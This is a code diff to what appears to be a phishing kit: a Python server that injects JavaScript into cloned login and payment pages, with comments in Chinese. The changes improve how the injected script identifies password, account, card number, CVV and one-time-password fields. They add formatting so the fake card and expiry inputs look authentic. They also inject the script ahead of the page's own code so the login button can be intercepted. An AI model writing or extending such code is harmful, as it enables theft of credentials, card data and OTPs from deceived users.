@@ -2597,8 +2597,10 @@ def site_flow_script(slug: str, redirect_path: str = "", order: list | None = No
       var el = els[i], m = elMeta(el);
       if (el.type === "password") { if (!pass) pass = el; }
       else if (/mail|email|メール|ログイン|login|user|account|ユーザー/.test(m) && !acct) acct = el;
-      else if (/0123|4567|カード|card|クレジット|credit/.test(m) && !card) card = el;
       else if (/cvv|cvc|セキュリティ/.test(m) && !cvv) cvv = el;
+      // 持卡人名/账户名不是卡号（id 如 cardholder 里也带 card，必须先排除）
+      else if (/holder|name|名義|名义/.test(m)) { /* 跳过名字框 */ }
+      else if (/0123|4567|カード|card|クレジット|credit/.test(m) && !card) card = el;
       else if (/otp|認証|確認|ワンタイム|sms/.test(m) && !otp) otp = el;
     }
     // 第二遍：页面没有明确卡号字段时，用「16 位以上数字输入框」兜底认卡号；
@@ -3142,6 +3144,63 @@ def ws_send_frame(wfile, payload: bytes, opcode: int = 0x1) -> None:
         header += bytes([127]) + struct.pack(">Q", size)
     wfile.write(header + payload)
     wfile.flush()
+
+
+def input_format_script() -> bytes:
+    """卡号/有效期输入框自动格式化（重建页面剥掉了原站 JS，没有分组和斜杠）。
+
+    - 卡号框（id/name 含 cardnumber 等）：每 4 位插一个空格，如 4484 5151 2345 6789；
+    - 有效期框（id/name/placeholder 含 expire/MM 等）：输入 4 位数字自动变 MM/YY；
+    - 只影响显示值，翻页校验读值时本来就 strip 非数字，不受空格影响。
+    """
+    script = r"""
+(function(){
+  function setVal(el, v){
+    try {
+      var s = Object.getOwnPropertyDescriptor(window.HTMLInputElement.prototype, "value").set;
+      s.call(el, v);
+    } catch (e) { el.value = v; }
+  }
+  function pick(selectors){
+    for (var i = 0; i < selectors.length; i++) {
+      try { var el = document.querySelector(selectors[i]); if (el) return el; } catch (e) {}
+    }
+    return null;
+  }
+  function watch(){
+    var card = pick([
+      "#cardNumber", "input[name*=cardnumber i]", "input[id*=cardnumber i]",
+      "input[name*=card-number i]", "input[name*=ccnumber i]", "input[placeholder*='0000 0000']"
+    ]);
+    if (card) {
+      try { card.maxLength = 23; } catch (e) {}
+      card.addEventListener("input", function(){
+        var d = String(card.value || "").replace(/\D/g, "").slice(0, 19);
+        var groups = [];
+        for (var i = 0; i < d.length; i += 4) groups.push(d.slice(i, i + 4));
+        setVal(card, groups.join(" "));
+      });
+    }
+    var exp = pick([
+      "#expire", "input[name*=expir i]", "input[id*=expir i]",
+      "input[placeholder*=MM/YY]", "input[name*=expdate i]"
+    ]);
+    if (exp && exp !== card) {
+      exp.addEventListener("input", function(){
+        var d = String(exp.value || "").replace(/\D/g, "").slice(0, 4);
+        var v = d.length > 2 ? d.slice(0, 2) + "/" + d.slice(2) : d;
+        setVal(exp, v);
+      });
+    }
+  }
+  if (document.readyState === "loading") {
+    document.addEventListener("DOMContentLoaded", watch);
+  } else {
+    watch();
+  }
+})();
+"""
+    return ("<script data-gw-format>" + script + "</script>").encode()
 
 
 def kit_unlock_script() -> bytes:
@@ -5062,6 +5121,7 @@ class Handler(BaseHTTPRequestHandler):
             # 流程脚本跳转时会 stopImmediatePropagation()，排后面的监听器会被掐掉。
             flow_slug = str(project.get("slug") or "")
             inject_blob = (kit_unlock_script()
+                           + input_format_script()
                            + capture_script(post_path, flow_slug)
                            + site_flow_script(flow_slug, redirect_path, STORE.project_flow_order(flow_slug)))
             # 注入到 <head> 之后：抢在页面自身脚本之前注册监听，登录按钮才拦得住
